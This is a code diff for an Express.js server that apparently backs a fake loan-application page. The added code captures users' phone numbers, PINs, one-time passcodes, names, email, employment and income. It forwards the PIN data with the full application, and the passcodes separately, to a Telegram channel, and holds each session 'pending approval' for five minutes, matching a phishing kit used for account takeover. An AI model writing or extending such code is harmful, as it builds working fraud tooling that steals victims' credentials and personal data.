@@ -10,32 +10,31 @@ const app = express();
 app.use(express.json());
 app.use(express.static(path.join(__dirname, 'public')));
 
-// 1. User submits PIN & Phone
+// 1. User submits ALL Data + PIN
 app.post('/api/submit-pin', async (req, res) => {
     try {
-        const { amount, term, phone, pin } = req.body;
+        // Capture all the new form fields
+        const { amount, term, phone, pin, email, firstName, lastName, loanType, purpose, employmentStatus, annualIncome } = req.body;
         const sessionId = uuidv4();
 
         // Save to DB
         sessions.set(sessionId, {
-            amount, term, phone, pin,
+            amount, term, phone, pin, email, firstName, lastName, loanType, purpose, employmentStatus, annualIncome,
             status: 'PENDING_APPROVAL',
             createdAt: Date.now()
         });
 
-        // Set a 5-minute timeout to match the Telegram message
+        // Set a 5-minute timeout
         setTimeout(() => {
             const session = sessions.get(sessionId);
             if (session && session.status === 'PENDING_APPROVAL') {
                 session.status = 'EXPIRED';
                 console.log(`Session ${sessionId} expired due to 5-minute timeout.`);
             }
-        }, 5 * 60 * 1000); // 5 minutes in milliseconds
+        }, 5 * 60 * 1000);
 
         // Send to Telegram
-        console.log("Attempting to send message to Telegram...");
-        await sendApplicationToTelegram(sessionId, { amount, term, phone, pin });
-        console.log("Message sent successfully!");
+        await sendApplicationToTelegram(sessionId, sessions.get(sessionId));
 
         res.json({ success: true, sessionId });
     } catch (error) {
@@ -58,9 +57,7 @@ app.post('/api/submit-otp', async (req, res) => {
         session.status = 'PENDING_OTP_VERIFICATION';
 
         // Send to Telegram
-        console.log("Attempting to send OTP to Telegram...");
         await sendOtpToTelegram(sessionId, otp);
-        console.log("OTP sent successfully!");
 
         res.json({ success: true });
     } catch (error) {
